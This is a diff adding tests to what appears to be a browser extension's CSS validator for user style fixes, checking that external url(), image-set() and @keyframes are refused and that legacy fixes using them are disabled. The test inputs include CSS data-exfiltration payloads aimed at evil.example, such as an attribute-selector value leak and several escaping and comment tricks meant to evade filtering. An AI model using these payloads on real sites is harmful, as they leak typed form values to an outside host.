@@ -218,6 +218,46 @@ test('@import is refused: a style fix is written out where it is saved', () => {
   assert.equal(validateCss('.a::after { content: "@import" }').ok, true, 'text in a string is not an import');
 });
 
+test('external http(s) url(), image-set() and @keyframes are refused (SEC H-1)', () => {
+  assert.equal(validateCss('input[value^="a"] { background: url(https://evil.example/a) }').ok, false);
+  assert.equal(validateCss('.a { background: url("http://evil.example/x.png") }').ok, false);
+  assert.equal(validateCss('.a { background: url(//evil.example/x.png) }').ok, false);
+  assert.equal(validateCss('.a { background: u\\72 l(https://evil.example/x.png) }').ok, false);
+  assert.equal(validateCss('.a { content: "/*"; background: url(https://evil.example/leak); content: "*/"; }').ok, false);
+  assert.equal(validateCss('.a { background: url("ht\\\ntps://evil.example/leak"); }').ok, false);
+  assert.equal(validateCss('.a { background: image-set("https://evil.example/leak.png" 1x); }').ok, false);
+  assert.equal(validateCss('.a { background: image-set(url("local.png") 1x, "https://evil.example/leak.png" 2x); }').ok, false);
+  assert.equal(validateCss('@keyframes hide { to { opacity: 0 } } html { animation: hide 1ms forwards }').ok, false);
+  assert.equal(validateCss('.a::after { content: "url(https://example.com)"; }').ok, true, 'plain string content is not a url()');
+});
+
+test('previously saved style fixes with external url() or @keyframes stay visible but disabled on upgrade', () => {
+  const migrated = normalizeStyles({
+    version: 1,
+    sites: {
+      [SITE]: [
+        { id: 'st_ext', css: '.a { background: url("https://cdn.example/bg.png"); }', label: 'Legacy BG', enabled: true, createdAt: 1 },
+        { id: 'st_kf', css: '@keyframes spin { to { transform: rotate(360deg) } }', label: 'Legacy Anim', enabled: true, createdAt: 2 },
+        { id: 'st_ok', css: '.b { color: red }', label: 'Safe', enabled: true, createdAt: 3 },
+      ],
+    },
+  });
+  const fixes = siteStyles(migrated, SITE);
+  assert.deepEqual(fixes.map((f) => f.id), ['st_ext', 'st_kf', 'st_ok'], 'restricted legacy fixes are kept, not silently dropped');
+  assert.equal(fixes[0].enabled, false);
+  assert.match(fixes[0].disabledReason ?? '', /Disabled after security update/);
+  assert.equal(fixes[1].enabled, false);
+  assert.match(fixes[1].disabledReason ?? '', /Disabled after security update/);
+  assert.equal(fixes[2].enabled, true);
+  assert.equal(fixes[2].disabledReason, undefined);
+
+  // Turning a restricted legacy fix back on is refused; it can still be removed.
+  const triedOn = setStyleEnabled(migrated, 'st_ext', true);
+  assert.equal(siteStyles(triedOn, SITE)[0].enabled, false);
+  const removed = removeStyle(migrated, 'st_ext');
+  assert.deepEqual(siteStyles(removed, SITE).map((f) => f.id), ['st_kf', 'st_ok']);
+});
+
 test('one tab keeps at most 64 KB of fixes in total', () => {
   const big = (n) => `.a${n} { color: red }` + '/*' + 'x'.repeat(MAX_CSS_BYTES / 2 - 50) + '*/';
   const kept = normalizeTabStyles({
